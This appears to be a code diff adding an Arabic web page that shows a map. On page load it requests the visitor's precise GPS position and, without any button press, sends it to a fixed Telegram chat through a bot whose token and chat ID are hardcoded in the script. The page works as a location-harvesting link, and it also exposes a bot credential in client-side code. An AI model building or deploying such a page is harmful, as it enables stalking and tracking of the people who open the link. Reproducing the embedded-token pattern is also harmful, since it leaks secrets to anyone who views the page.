@@ -1,0 +1,79 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>تتبع موقعي</title>
+<link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css"/>
+<style>
+body{margin:0;font-family:'Tahoma';background:#f0f0f0}
+#map{height:100vh}
+#status{position:fixed;top:10px;right:10px;z-index:1000;background:#0088cc;color:white;padding:10px 15px;border-radius:8px;font-size:14px;box-shadow:0 2px 5px #0003}
+</style>
+</head>
+<body>
+<div id="status">⏳ جاري جلب موقعك...</div>
+<div id="map"></div>
+
+<script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
+<script>
+const BOT_TOKEN = "8795572692:AAGqk-CMvxXFV3Q-Zb_w7m2tVwP9bH6GvkQ";
+const CHAT_ID = "5176085266";
+const status = document.getElementById('status');
+
+// 1. خريطة
+const map = L.map('map').setView([17.698, 33.976], 13);
+L.tileLayer('https://{s}.tile.openstreetmap.org/{z}/{x}/{y}.png').addTo(map);
+let marker;
+
+function updateMap(lat, lon){
+  map.setView([lat, lon], 16);
+  if(marker) marker.remove();
+  marker = L.marker([lat, lon]).addTo(map).bindPopup('تم الحفظ: ' + new Date().toLocaleTimeString('ar-EG')).openPopup();
+}
+
+// 2. ارسل الموقع لتلجرام تلقائي
+async function sendLocation(lat, lon){
+  const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`;
+  const body = new URLSearchParams({
+    chat_id: CHAT_ID,
+    latitude: lat,
+    longitude: lon
+  });
+
+  try{
+    const res = await fetch(url, {method: 'POST', body});
+    if(res.ok){
+      status.innerText = "✅ تم حفظ موقعك في تلجرام";
+    } else {
+      status.innerText = "❌ فشل إرسال الموقع";
+    }
+  }catch(e){
+    status.innerText = "❌ خطأ في الشبكة";
+  }
+}
+
+// 3. أول ما الصفحة تفتح = جيب الموقع
+window.onload = function(){
+  if(!navigator.geolocation){
+    status.innerText = "المتصفح ما يدعم GPS";
+    return;
+  }
+
+  navigator.geolocation.getCurrentPosition(
+    pos => {
+      const lat = pos.coords.latitude;
+      const lon = pos.coords.longitude;
+      updateMap(lat, lon);
+      sendLocation(lat, lon); // ارسل فورا بدون زر
+    },
+    err => {
+      if(err.code == 1) status.innerText = "🚫 رفضت إذن الموقع. فعله من المتصفح";
+      else status.innerText = "⚠️ ما قدرت اجيب الموقع. فعل GPS";
+    },
+    {enableHighAccuracy: true, timeout: 10000, maximumAge: 0}
+  );
+};
+</script>
+</body>
+</html>
